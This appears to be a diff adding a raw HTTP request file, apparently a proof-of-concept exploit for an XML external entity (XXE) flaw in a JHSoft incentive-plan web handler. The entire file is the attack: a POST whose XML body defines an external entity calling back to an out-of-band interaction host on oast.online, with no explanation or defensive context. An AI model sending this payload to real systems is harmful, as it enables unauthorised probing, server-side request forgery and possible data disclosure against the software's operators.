@@ -1,0 +1,12 @@
+POST /c6/JHSoft.Web.IncentivePlan/IncentivePlanSignedHander.aspx/?type=saveitemjudgement HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 158
+Content-Type: application/Xml
+User-Agent: Mozilla/5.0 (Windows NT 5.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/35.0.3319.102 Safari/537.36
+
+<?xml version="1.0" encoding="UTF-8" ?>
+<!DOCTYPE ANY [
+<!ENTITY xxe SYSTEM "http://d3qqel9lt95jmc599a70ri18fy3dbxbbf.oast.online" >]>
+<value>&xxe;</value>
